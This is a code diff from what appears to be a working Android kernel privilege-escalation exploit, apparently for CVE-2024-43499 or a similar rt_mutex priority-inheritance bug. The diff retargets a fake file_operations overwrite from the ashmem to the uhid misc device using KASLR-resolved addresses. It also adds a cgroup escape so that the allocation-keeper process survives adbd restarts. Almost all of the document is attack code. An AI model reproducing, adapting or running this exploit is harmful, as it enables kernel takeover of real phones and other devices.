@@ -20,6 +20,7 @@ int memfd_leak;
  * state where a fresh attempt can panic inside rt_mutex_adjust_prio_chain. */
 int stamp_stage_failed;
 extern int cfi_restore_failed; /* fops.c */
+extern int cgroup_escape_self(void); /* relay.c */
 
 /* Payload word indices live in exp64/payload.h: the orchestrator fills the
  * buffer at word k, and exp64/stack.c copies word k onto waiter+8*k. */
@@ -39,7 +40,7 @@ static void build_exp_buffer_fops(uint64_t *buf) {
    * (the .llseek slot) — repaired by repair_fake_fops_llseek(). */
   buf[EXP_W_TREE_PC] = fake_fops;
   buf[EXP_W_TREE_RIGHT] = 0;
-  buf[EXP_W_TREE_LEFT] = kaslr_image_addr(ASHMEM_MISC_FOPS);
+  buf[EXP_W_TREE_LEFT] = kaslr_image_addr(UHID_MISC_FOPS);
 
   buf[EXP_W_PI_TREE_PC] = 0;
   buf[EXP_W_PI_TREE_RIGHT] = 0;
@@ -52,7 +53,7 @@ static void build_exp_buffer_fops(uint64_t *buf) {
 
   pr_info("exp64 payload fake_fops=%016llx fake_lock=%016llx write_target=%016llx\n",
           (unsigned long long)fake_fops, (unsigned long long)fake_lock,
-          (unsigned long long)kaslr_image_addr(ASHMEM_MISC_FOPS));
+          (unsigned long long)kaslr_image_addr(UHID_MISC_FOPS));
 }
 
 int doreplacefops(void) {
@@ -144,6 +145,11 @@ static pid_t spawn_allocation_keeper(void) {
   syscall(SYS_prctl, PR_SET_PDEATHSIG, 0, 0, 0, 0);
   syscall(SYS_prctl, PR_SET_NAME, "cve43499-hold", 0, 0, 0);
   syscall(SYS_setsid);
+  /* Best-effort escape from the adbd/Shizuku service cgroup (init SIGKILLs
+   * that subtree on USB reconfiguration / adbd restart).  The keeper is
+   * uid 2000 in this build, so the write is normally denied; the hu relay
+   * performs the same escape while privileged (relay.c). */
+  cgroup_escape_self();
 
   int null_fd = (int)syscall(SYS_openat, AT_FDCWD, "/dev/null", O_RDWR | O_CLOEXEC, 0);
   if (null_fd >= 0) {
